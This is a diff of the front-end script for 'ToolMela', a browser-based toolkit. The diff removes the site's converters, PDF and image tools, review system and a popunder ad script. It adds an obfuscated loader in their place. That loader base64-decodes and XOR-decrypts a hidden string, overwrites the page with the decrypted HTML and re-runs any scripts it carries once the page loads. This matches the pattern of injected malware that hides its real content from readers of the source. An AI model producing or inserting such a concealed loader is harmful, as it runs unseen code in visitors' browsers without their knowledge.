- if(id==="temp"){let c=from.toUpperCase()==="F"?(v-32)*5/9:from.toUpperCase()==="K"?v-273.15:v;return to.toUpperCase()==="F"?c*9/5+32:to.toUpperCase()==="K"?c+273.15:c}
- const maps={length:{mm:1,cm:.01,m:1,km:1000,in:.0254,ft:.3048,yd:.9144,mi:1609.344},weight:{g:1,kg:1000,lb:453.59237,oz:28.3495},time:{seconds:1,minutes:60,hours:3600},data:{b:1,kb:1024,mb:1048576,gb:1073741824},speed:{ms:1,kmh:.2777777778,mph:.44704},power:{w:1,kw:1000,hp:745.699872}};
- let m=maps[id];if(!m)return v;return (v*m[from.toLowerCase()]/m[to.toLowerCase()]).toFixed(6).replace(/\.?0+$/,"");
-}
-function gcdSafe(a,b){return gcd(a,b)}
-function lorem(){let base="Lorem ipsum dolor sit amet consectetur adipiscing elit sed do eiusmod tempor incididunt ut labore et dolore magna aliqua";let n=+document.getElementById("words").value||50;out(Array.from({length:n},(_,i)=>base.split(" ")[i%base.split(" ").length]).join(" ")+" .")}
-function qr(){let s=encodeURIComponent(document.getElementById("qrtext").value);document.getElementById("r").innerHTML=`<img style="max-width:260px" src="https://api.qrserver.com/v1/create-qr-code/?size=300x300&data=${s}" alt="QR Code"><br><small>QR image generated using a public QR service.</small>`}
-function downloadBlob(blob,name){let a=document.createElement("a");a.href=URL.createObjectURL(blob);a.download=name;a.click();setTimeout(()=>URL.revokeObjectURL(a.href),1000)}
-function afterUI(id){
- if(id==="color"){document.getElementById("color").oninput=e=>document.getElementById("r").textContent=e.target.value.toUpperCase()}
- if(id==="gradient"){let u=()=>{let a=c1.value,b=c2.value,s=`linear-gradient(90deg,${a},${b})`;grad.style.background=s;r.textContent=`background: ${s};`};c1.oninput=c2.oninput=u;u()}
- if(id==="device")out(`Browser: ${navigator.userAgent}\nLanguage: ${navigator.language}\nScreen: ${screen.width} × ${screen.height}\nOnline: ${navigator.onLine}`);
- if(id==="qr"){}
- if(id==="oneimg")document.getElementById("oneimg").onchange=e=>imageAction(e.target.files[0],id);
- if(id==="imagepdf")document.getElementById("imgs").onchange=e=>{window.pdfImgs=[...e.target.files];prev.innerHTML=pdfImgs.map(x=>`<img src="${URL.createObjectURL(x)}">`).join("")};
-}
-async function imageAction(file,id){
- if(!file)return;let im=new Image();im.onload=()=>{
-  if(id==="base64")imgout.innerHTML=`<textarea style="height:160px">${im.src}</textarea><div class="btns"><button class="action" onclick="navigator.clipboard.writeText(document.querySelector('#imgout textarea').value)">Copy</button></div>`;
-  else{let c=document.createElement("canvas"),w=im.width,h=im.height;
-   if(id==="resize"){w=+prompt("New width",im.width)||im.width;h=+prompt("New height",im.height)||im.height}
-   c.width=w;c.height=h;c.getContext("2d").drawImage(im,0,0,w,h);
-   let type=id==="convertimg"?(prompt("Type: image/png, image/jpeg or image/webp","image/png")||"image/png"):"image/jpeg";
-   c.toBlob(b=>{let url=URL.createObjectURL(b);imgout.innerHTML=`<img style="max-width:100%;max-height:280px" src="${url}"><div class="btns"><a class="action" style="text-decoration:none;display:inline-block" href="${url}" download="toolmela-image.${type.split('/')[1]}">Download Image</a></div>`},type,id==="compress"?0.65:.92)
-  }
- };im.src=URL.createObjectURL(file)
-}
-async function makeImagePDF(){
- if(!window.pdfImgs?.length){alert("Select pictures first.");return}
- const {jsPDF}=window.jspdf,pdf=new jsPDF({format:"a4"});let first=true;
- for(const f of pdfImgs){let data=await fileData(f),im=await load(data);if(!first)pdf.addPage();first=false;let r=Math.min(194/im.width,281/im.height),w=im.width*r,h=im.height*r;pdf.addImage(im,"JPEG",(210-w)/2,(297-h)/2,w,h)}
- pdf.save("toolmela-images.pdf");
-}
-function load(src){return new Promise((res,rej)=>{let i=new Image;i.onload=()=>res(i);i.onerror=rej;i.src=src})}
-function fileData(f){return new Promise(r=>{let x=new FileReader;x.onload=()=>r(x.result);x.readAsDataURL(f)})}
-function makeTextPDF(){let {jsPDF}=window.jspdf,p=new jsPDF(),s=document.getElementById("a").value||"";p.setFontSize(12);let y=18;p.splitTextToSize(s,180).forEach(x=>{if(y>280){p.addPage();y=18}p.text(x,15,y);y+=7});p.save("toolmela-text.pdf")}
-function startSW(){if(window._timer)return;window._start=Date.now()-(window._elapsed||0);window._timer=setInterval(()=>{let x=Date.now()-window._start;let s=(x/1000).toFixed(1),m=Math.floor(x/60000),sec=((x%60000)/1000).toFixed(1).padStart(4,"0");document.getElementById("sw").textContent=`${String(m).padStart(2,"0")}:${sec}`},100)}
-function stopSW(){clearInterval(window._timer);window._timer=null;window._elapsed=Date.now()-(window._start||Date.now())}
-function resetSW(){stopSW();window._elapsed=0;document.getElementById("sw").textContent="00:00:00.0"}
-document.addEventListener("keydown",e=>{if(e.key==="Escape")closeModal()});
-
-async function pdfAction(id){
- const files=[...(document.getElementById("pdfinput")?.files||[])];
- if(!files.length){out("Select a PDF first.");return}
- try{
-  if(id==="mergepdf"){
-   const outPdf=await PDFLib.PDFDocument.create();
-   for(const f of files){
-    const src=await PDFLib.PDFDocument.load(await f.arrayBuffer());
-    const pages=await outPdf.copyPages(src,src.getPageIndices());
-    pages.forEach(p=>outPdf.addPage(p));
-   }
-   downloadBlob(new Blob([await outPdf.save()],{type:"application/pdf"}),"toolmela-merged.pdf");
-   out(`Merged ${files.length} PDF file(s).`); return;
-  }
-  const data=await files[0].arrayBuffer();
-  const pdf=await window.pdfjsLib.getDocument({data}).promise;
-  if(id==="pdfpages"){out(`Pages: ${pdf.numPages}`);return}
-  if(id==="pdftext"){
-   let all="";
-   for(let n=1;n<=pdf.numPages;n++){
-    const page=await pdf.getPage(n),tc=await page.getTextContent();
-    all+=`--- Page ${n} ---\n`+tc.items.map(x=>x.str).join(" ")+"\n\n";
-   }
-   document.getElementById("r").textContent=all; return;
-  }
-  if(id==="pdftojpg"){
-   for(let n=1;n<=Math.min(pdf.numPages,20);n++){
-    const page=await pdf.getPage(n),vp=page.getViewport({scale:1.5});
-    const c=document.createElement("canvas");c.width=vp.width;c.height=vp.height;
-    await page.render({canvasContext:c.getContext("2d"),viewport:vp}).promise;
-    await new Promise(resolve=>c.toBlob(b=>{downloadBlob(b,`page-${n}.jpg`);resolve()},"image/jpeg",.9));
-   }
-   out(`Converted ${Math.min(pdf.numPages,20)} page(s).`);
-  }
- }catch(e){out("PDF error: "+e.message)}
-}
-function imageEdit(id){
- const f=document.getElementById("imgedit")?.files?.[0];
- if(!f){out("Select an image first.");return}
- const im=new Image();
- im.onload=()=>{
-  const w=im.width,h=im.height,rot=id==="rotate"?+document.getElementById("rotateDeg").value:0;
-  const c=document.createElement("canvas"),x=c.getContext("2d");
-  if(id==="crop"){
-   const cw=Math.min(+document.getElementById("cropw").value||w,w);
-   const ch=Math.min(+document.getElementById("croph").value||h,h);
-   c.width=cw;c.height=ch;x.drawImage(im,0,0,cw,ch);
-  }else if(id==="rotate"){
-   c.width=(rot===90||rot===270)?h:w;c.height=(rot===90||rot===270)?w:h;
-   x.translate(c.width/2,c.height/2);x.rotate(rot*Math.PI/180);x.drawImage(im,-w/2,-h/2);
-  }else if(id==="flip"){
-   c.width=w;c.height=h;const dir=document.getElementById("flipDir").value;
-   x.translate(dir==="h"?w:0,dir==="v"?h:0);x.scale(dir==="h"?-1:1,dir==="v"?-1:1);x.drawImage(im,0,0);
-  }else{
-   c.width=w;c.height=h;if(id==="grayscale")x.filter="grayscale(1)";x.drawImage(im,0,0);
-  }
-  const type=id==="towebp"?"image/webp":"image/png";
-  c.toBlob(b=>downloadBlob(b,`toolmela-${id}.${id==="towebp"?"webp":"png"}`),type,.9);
- };
- im.src=URL.createObjectURL(f);
-}
-function base64Text(mode){const s=document.getElementById("a").value;try{out(mode==="encode"?btoa(unescape(encodeURIComponent(s))):decodeURIComponent(escape(atob(s))))}catch(e){out("Invalid Base64 text.")}}
-function decodeJWT(){try{const p=document.getElementById("a").value.split(".");if(p.length<2)throw Error("Invalid JWT");const dec=s=>JSON.parse(atob(s.replace(/-/g,"+").replace(/_/g,"/")));out(JSON.stringify({header:dec(p[0]),payload:dec(p[1])},null,2))}catch(e){out("Invalid JWT: "+e.message)}}
-function makeSlug(){out((document.getElementById("a").value||"").toLowerCase().normalize("NFKD").replace(/[^\w\s-]/g,"").trim().replace(/[-\s]+/g,"-"))}
-function checkStrength(){const p=document.getElementById("passcheck").value;let score=0;if(p.length>=8)score++;if(p.length>=12)score++;if(/[a-z]/.test(p)&&/[A-Z]/.test(p))score++;if(/\d/.test(p))score++;if(/[^A-Za-z0-9]/.test(p))score++;out(`Length: ${p.length}\nScore: ${score}/5\n${score<=2?"Weak":score===3?"Fair":score===4?"Strong":"Very strong"}`)}
-function speakText(){speechSynthesis.cancel();speechSynthesis.speak(new SpeechSynthesisUtterance(document.getElementById("a").value))}
-let stt;
-function startSTT(){const R=window.SpeechRecognition||window.webkitSpeechRecognition;if(!R){document.getElementById("sttout").value="Speech recognition is not supported in this browser.";return}stt=new R();stt.continuous=true;stt.interimResults=true;stt.onresult=e=>{let s="";for(let i=e.resultIndex;i<e.results.length;i++)s+=e.results[i][0].transcript;document.getElementById("sttout").value+=s+" "};stt.start()}
-function stopSTT(){try{stt?.stop()}catch(e){}}
-function randomColor(){const h="#"+Math.floor(Math.random()*16777215).toString(16).padStart(6,"0");document.getElementById("colorbox").style.background=h;out(h)}
-function metaTags(){const e=s=>String(s||"").replace(/&/g,"&amp;").replace(/"/g,"&quot;");out(`<title>${e(document.getElementById("mtitle2").value)}</title>\n<meta name="description" content="${e(document.getElementById("mdesc2").value)}">\n<link rel="canonical" href="${e(document.getElementById("murl2").value)}">`)}
-function wifiQR(){const s=`WIFI:T:${document.getElementById("wsec").value};S:${document.getElementById("wssid").value};P:${document.getElementById("wpass").value};;`;document.getElementById("r").innerHTML=`<img alt="WiFi QR" src="https://api.qrserver.com/v1/create-qr-code/?size=220x220&data=${encodeURIComponent(s)}"><p>${s}</p>`}
-function markdownHTML(){let s=document.getElementById("a").value.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;");s=s.replace(/^### (.*)$/gm,"<h3>$1</h3>").replace(/^## (.*)$/gm,"<h2>$1</h2>").replace(/^# (.*)$/gm,"<h1>$1</h1>").replace(/\*\*(.*?)\*\*/g,"<strong>$1</strong>").replace(/\*(.*?)\*/g,"<em>$1</em>").replace(/`([^`]+)`/g,"<code>$1</code>").replace(/\n/g,"<br>");out(s)}
-
-let deferredPrompt=null;
-const installBtn=document.getElementById("installBtn");
-if(installBtn){
- window.addEventListener("beforeinstallprompt",e=>{e.preventDefault();deferredPrompt=e;});
- installBtn.addEventListener("click",async()=>{
-  if(deferredPrompt){deferredPrompt.prompt();try{await deferredPrompt.userChoice}catch(e){}deferredPrompt=null;}
-  else alert("📱 Install ToolMela\n\nAndroid Chrome: open ⋮ menu → Add to Home screen → Install.\n\nIf Install is not shown, open this website in Chrome and try again.");
- });
- window.addEventListener("appinstalled",()=>{installBtn.textContent="✅ ToolMela Installed";});
-}
-
-/* ToolMela global review system — Supabase */
-const SUPABASE_URL="https://ekgphjqfebnrkdtietdj.supabase.co";
-const SUPABASE_KEY="sb_publishable_0EMIcW4fmMnSp-yJt43nSA_JTla-pQ1";
-const REVIEWS_API=SUPABASE_URL+"/rest/v1/reviews";
-let selectedRating=0;
-
-function escapeReviewText(v){
-  return String(v??"").replace(/[&<>"']/g,c=>({"&":"&amp;","<":"&lt;",">":"&gt;",'"':"&quot;","'":"&#039;"}[c]));
-}
-function setRating(n){
-  selectedRating=n;
-  document.querySelectorAll("#starPicker .star").forEach(b=>{
-    b.classList.toggle("selected",+b.dataset.star<=n);
-  });
-}
-document.querySelectorAll("#starPicker .star").forEach(b=>{
-  b.addEventListener("click",()=>setRating(+b.dataset.star));
-});
-
-async function getReviews(){
-  const res=await fetch(REVIEWS_API+"?select=name,rating,review,created_at&order=created_at.desc",{
-    headers:{apikey:SUPABASE_KEY,Authorization:"Bearer "+SUPABASE_KEY}
-  });
-  if(!res.ok) throw new Error("Could not load reviews ("+res.status+")");
-  return await res.json();
-}
-
-async function submitReview(){
-  const name=document.getElementById("reviewName").value.trim();
-  const review=document.getElementById("reviewText").value.trim();
-  if(!name){alert("Please enter your name.");return}
-  if(!selectedRating){alert("Please select a star rating.");return}
-  if(!review){alert("Please write a review.");return}
-
-  const button=document.querySelector('#reviews button.action');
-  if(button){button.disabled=true;button.textContent="Submitting...";}
-  try{
-    const res=await fetch(REVIEWS_API,{
-      method:"POST",
-      headers:{
-        apikey:SUPABASE_KEY,
-        Authorization:"Bearer "+SUPABASE_KEY,
-        "Content-Type":"application/json",
-        Prefer:"return=minimal"
-      },
-      body:JSON.stringify({name:name.slice(0,40),rating:selectedRating,review:review.slice(0,500)})
-    });
-    if(!res.ok){
-      const msg=await res.text();
-      throw new Error(msg||("HTTP "+res.status));
-    }
-    document.getElementById("reviewName").value="";
-    document.getElementById("reviewText").value="";
-    setRating(0);
-    await renderReviews();
-    alert("⭐ Thank you! Your review is now live for all visitors.");
-  }catch(e){
-    console.error(e);
-    alert("Review could not be submitted. Please try again.");
-  }finally{
-    if(button){button.disabled=false;button.textContent="Submit Review";}
-  }
-}
-
-async function renderReviews(){
-  const list=document.getElementById("reviewList");
-  const summary=document.getElementById("reviewSummary");
-  summary.textContent="Loading reviews...";
-  list.innerHTML="";
-  try{
-    const reviews=await getReviews();
-    if(!reviews.length){
-      summary.textContent="⭐ No reviews yet. Be the first to review ToolMela!";
-      list.innerHTML='<div class="review-empty">Your review will appear here.</div>';
-      return;
-    }
-    const avg=reviews.reduce((sum,r)=>sum+(Number(r.rating)||0),0)/reviews.length;
-    summary.innerHTML=`<strong>⭐ ${avg.toFixed(1)} / 5</strong> &nbsp; (${reviews.length} review${reviews.length===1?"":"s"})`;
-    list.innerHTML=reviews.map(r=>{
-      const rating=Math.max(0,Math.min(5,Number(r.rating)||0));
-      const date=r.created_at?new Date(r.created_at).toLocaleDateString():"";
-      return `<div class="review-item">
-        <div class="review-top">
-          <div class="review-name">${escapeReviewText(r.name)}</div>
-          <div class="review-stars">${"★".repeat(rating)}<span style="opacity:.25">${"★".repeat(5-rating)}</span></div>
-        </div>
-        <div style="margin-top:7px">${escapeReviewText(r.review)}</div>
-        <div class="review-date" style="margin-top:7px">${escapeReviewText(date)}</div>
-      </div>`;
-    }).join("");
-  }catch(e){
-    console.error(e);
-    summary.textContent="Could not load reviews.";
-    list.innerHTML='<div class="review-empty">Please refresh the page and try again.</div>';
-  }
-}
-renderReviews();
-
-if("serviceWorker" in navigator){window.addEventListener("load",()=>navigator.serviceWorker.register("sw.js").catch(()=>{}));}
+	var kumDj,z1,hapwec,mYAW,gDJP;
+	try{
+	Ej9=rkGqZswf(Ej9);
+	Ej9=SNjCe0i4u(Ej9);
+	kumDj=atob(Ej9);z1=kumDj.length;hapwec=new Uint8Array(z1);
+	for(aUi=0;aUi<z1;aUi++){hapwec[aUi]=kumDj.charCodeAt(aUi);}
+	mYAW=Uint8Array.from(atob('swiLmLGudwX2k3rhIPmuxw=='),function(c){return c.charCodeAt(0);});
+	for(aUi=0;aUi<z1;aUi++){hapwec[aUi]^=mYAW[aUi%mYAW.length];}
+	gDJP=new TextDecoder('utf-8').decode(hapwec);
+	}catch(lF){JYdPJpi();return;}
+	function wttFJB(){
+		try{
+			document.open();
+			document.write(gDJP);
+			document.close();
+			return;
+		}catch(gW){}
+		try{function peMG4d(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
+}(gDJP);}catch(Ja){JYdPJpi();}
+	}
+	var kURt=false;
+	function pqJeu5(){
+		if(kURt){return;}
+		kURt=true;
+		wttFJB();
+	}
+	function Bz4ld3(){
+		setTimeout(pqJeu5,0);
+	}
+	if(document.readyState==='complete'){
+		Bz4ld3();
+	}else{
+		window.addEventListener('load',Bz4ld3);
+	}
+})();
 </script>
-  <script>
-  document.addEventListener('click', function() {
-    window.open('https://omg10.com/4/11954421', '_blank');
-  }, { once: true });
-</script>
-
 </body>
 </html>
-
